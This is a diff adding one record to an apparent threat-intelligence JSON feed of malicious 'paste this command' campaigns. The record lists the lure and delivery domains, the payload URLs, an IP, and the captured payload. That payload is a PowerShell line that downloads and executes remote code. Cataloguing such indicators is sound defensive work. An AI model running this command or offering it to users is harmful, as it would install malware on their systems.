@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "truenorthh.cyou",
+    "DeliveryUrl": [
+      "cloudfire.cfd"
+    ],
+    "PayloadUrl": [
+      "https://cloudfire.cfd/CdnEyzQbCa30qj3J=fdf0550e63c5209a"
+    ],
+    "IP": [
+      "172.67.132.69"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://cloudfire[.]cfd/CdnEyzQbCa30qj3J=fdf0550e63c5209a' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloudfire.cfd/CdnEyzQbCa30qj3J=fdf0550e63c5209a"
+    ],
+    "ReportId": "cmxdngyw601ew0omlyaz4nji4",
+    "ScannedAt": "2026-12-07T19:15:10.174000+00:00"
+  },
+  {
     "UrlDomain": "themoon24.net",
     "DeliveryUrl": [
       "browse-gh-codes.beer",
